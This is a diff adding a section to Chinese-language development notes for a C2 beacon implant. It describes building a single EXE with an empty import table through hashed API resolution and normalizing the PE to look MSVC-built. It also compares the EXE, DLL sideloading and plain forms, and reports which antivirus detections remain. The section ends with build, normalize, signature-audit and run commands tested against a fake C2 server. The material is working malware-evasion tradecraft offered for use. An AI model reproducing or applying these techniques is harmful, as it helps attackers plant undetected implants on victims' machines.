@@ -240,3 +240,58 @@ host alive=True
 2. **IAT Hiding ≠ 零导入**：`DllMain` 用的线程/定时器 API 仍会进 `.idata`（只有 KERNEL32）。想更干净就得把这些调用也改成哈希解析（工作量中等，收益一般）。
 3. **宿主信誉**：优先选签名良好、行为面干净的宿主；DLL 侧叠第 1 轮（去家族明文 + PE 归一化）收益最大。
 4. **进程侧指纹**：白加黑会暴露"签名宿主 + 非签名 DLL 的模块列表"，这是内存扫描（MSE `!MTB`、GDATA `Gen:Heur`）最容易命中的点，静态层改不到，需要后续做模块隐藏/手工映射。
+---
+
+## 9. 单 EXE + IAT Hiding（实测）
+
+### 9.1 结果
+
+```powershell
+.axwork\build-beacon.ps1 -Transport http -Arch x64 -Format Exe -IatHiding
+# -> .axwork\beacon-http-Exe-iathide\agent.x64.exe   103936 字节
+```
+
+| 项 | 单 EXE + IAT Hiding | 对比：EXE（无 IAT Hiding） | 对比：DLL + IAT Hiding |
+|---|---|---|---|
+| 大小 | 103936 | 116224 | 105472 |
+| 导入表 | **空**（`.idata` 0x18，导入目录只有结束符，`objdump -p` 无任何 `DLL Name`） | KERNEL32 + msvcrt / 31 函数 | 只有 KERNEL32 |
+| 段 | `.text .data .rdata .bss .idata .reloc`（6 个） | 10 个 | 7 个（含 `.edata`） |
+| 入口 | `WinMain`（`-Wl,-e,WinMain`，与 `pl_main.go:691` 一致） | `main` | `DllMain` |
+| RICH | 无（`pe_normalize.py` 可注入） | 无 | 无 |
+| 字符串 | 只剩 `\\.\pipe\` | `\\.\pipe\` + `msvcrt.dll` +（旧版）`bcrypt` | 只剩 `\\.\pipe\` |
+
+**功能实测（假 C2）**：直接运行 → 上线、`session key` 取得、BOF 执行并回包
+`hello from bof, int=7`；用 `pe_normalize.py --seed 9001` 归一化后再跑一遍，同样正常。
+
+### 9.2 三种形态怎么选
+
+| 场景 | 选择 | 理由 |
+|---|---|---|
+| 需要落地单文件、要最干净的静态面 | **单 EXE + IAT Hiding** | 导入表为空、6 个段、无 msvcrt，静态特征最少 |
+| 需要白加黑（签名宿主） | DLL + IAT Hiding | 有 `.edata` 供宿主调用；代价是"签名宿主 + 非签名模块"这条内存侧指纹 |
+| 需要最大兼容性 / 排查问题 | 普通 EXE | 有 msvcrt，出问题最容易定位（其他两形态出问题基本只能靠 dbg 版插桩） |
+
+### 9.3 单 EXE + IAT Hiding 的注意点
+
+1. **`objdump -p` 看不到任何导入是正常现象**，不是构建失败；`sig_audit.py` 里会同时提示
+   "只有 KERNEL32 + msvcrt"（那是脚本对 `DLL=0` 的兜底文案，忽略即可）。
+2. **所有 API 都走哈希解析**（`ApiLoader`），所以 §6 的"换种子"对它的影响最大：
+   一旦种子和 `ApiDefines.h` 不同步，表现就是**进程启动即退出、0 个请求**。
+3. **调试手段只剩两条**：dbg 版 agent（`build-dbg.ps1` 会写 `agent_crypto.log`）、
+   以及用 `scripts/test_bof.py` 类的注入器观察网络侧行为。
+4. **静态层已经到底了**：空导入 + 6 段 + 无 RICH 的 PE，剩下的检出（MSE `!MTB`、ESET `Win64/Agent.IXC`、
+   GDATA `Gen:Heur`）基本是代码骨架与运行时行为，需要第 2 轮的 clang codegen 或行为层改动。
+
+### 9.4 本地复现命令
+
+```powershell
+# 生成
+.axwork\build-beacon.ps1 -Transport http -Arch x64 -Format Exe -IatHiding
+# 归一化（注入 RICH、段名 MSVC 化、时间戳随机、重算校验和）
+python tools\pe_normalize.py -i .axwork\beacon-http-Exe-iathide\agent.x64.exe -o agent.sig.exe --seed 9001
+# 体检
+python tools\sig_audit.py agent.sig.exe
+# 连通性（假 C2）
+python .axwork\probe\fakesrv.py 8443 "bof:<...>\hello.x64.o" plain 7
+.\agent.sig.exe
+```
